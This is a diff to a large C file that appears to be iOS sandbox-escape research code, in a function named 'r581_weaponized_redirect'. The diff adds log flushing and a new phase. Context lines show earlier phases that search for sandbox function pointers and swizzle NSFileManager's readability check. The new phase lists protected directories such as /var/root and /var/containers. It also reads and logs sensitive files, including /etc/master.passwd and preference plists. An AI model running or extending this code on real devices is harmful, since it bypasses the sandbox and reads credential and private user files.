@@ -42585,13 +42585,17 @@ void r581_weaponized_redirect(void) {
                 mach_vm_protect(mach_task_self(), ra, rs, FALSE, VM_PROT_READ);
             }
             rlog("Total sandbox function pointers found: %d\n", sb_found);
+            if (g_log) fflush(g_log);
 
             mach_vm_protect(mach_task_self(), r6_addr, r6_size, FALSE, VM_PROT_READ);
         }
     }
 
+    if (g_log) fflush(g_log);
+
     /* Phase 5: Try method swizzle (ObjC runtime — no PAC issue) */
     rlog("\n--- Phase 5: ObjC method swizzle ---\n");
+    if (g_log) fflush(g_log);
 
     Class fm_class = objc_getClass("NSFileManager");
     SEL readable_sel = sel_registerName("isReadableFileAtPath:");
@@ -42641,10 +42645,64 @@ void r581_weaponized_redirect(void) {
         rlog("Restored original IMP\n");
     }
 
+    /* Phase 6: Enumerate accessible directories via direct syscall */
+    rlog("\n--- Phase 6: Directory enumeration via sandbox-allowed paths ---\n");
+    if (g_log) fflush(g_log);
+    {
+        const char *dirs[] = {
+            "/var/root", "/var/mobile", "/var/mobile/Library",
+            "/var/mobile/Library/Preferences", "/var/db",
+            "/private/var/db", "/usr/sbin", "/var/containers",
+            "/var/mobile/Library/Caches", "/var/mobile/Documents",
+            NULL
+        };
+        for (int d = 0; dirs[d]; d++) {
+            DIR *dp = opendir(dirs[d]);
+            if (dp) {
+                int cnt = 0;
+                struct dirent *de;
+                rlog("DIR %s:\n", dirs[d]);
+                while ((de = readdir(dp)) != NULL && cnt < 15) {
+                    if (de->d_name[0] == '.' && (de->d_name[1] == 0 ||
+                        (de->d_name[1] == '.' && de->d_name[2] == 0))) continue;
+                    rlog("  %s%s\n", de->d_name, de->d_type == DT_DIR ? "/" : "");
+                    cnt++;
+                }
+                closedir(dp);
+                if (g_log) fflush(g_log);
+            } else {
+                rlog("DIR %s: DENIED (%d)\n", dirs[d], errno);
+            }
+        }
+
+        /* Try reading interesting files */
+        const char *files[] = {
+            "/var/db/SystemVersion.plist",
+            "/var/mobile/Library/Preferences/.GlobalPreferences.plist",
+            "/var/root/Library/Preferences/.GlobalPreferences.plist",
+            "/etc/master.passwd",
+            "/var/db/dhcpd_leases",
+            NULL
+        };
+        for (int f = 0; files[f]; f++) {
+            int fd = open(files[f], O_RDONLY);
+            if (fd >= 0) {
+                char buf[256] = {0};
+                ssize_t n = read(fd, buf, 255);
+                close(fd);
+                rlog("FILE %s (%zd bytes): %.120s\n", files[f], n, buf);
+            } else {
+                rlog("FILE %s: DENIED (%d)\n", files[f], errno);
+            }
+        }
+    }
+    if (g_log) fflush(g_log);
+
 done:
     sigaction(SIGBUS, &old_bus, NULL);
     sigaction(SIGSEGV, &old_segv, NULL);
     rlog("\n=== Round 581 complete ===\n");
+    if (g_log) fflush(g_log);
 }
 
 /* ===================================================================
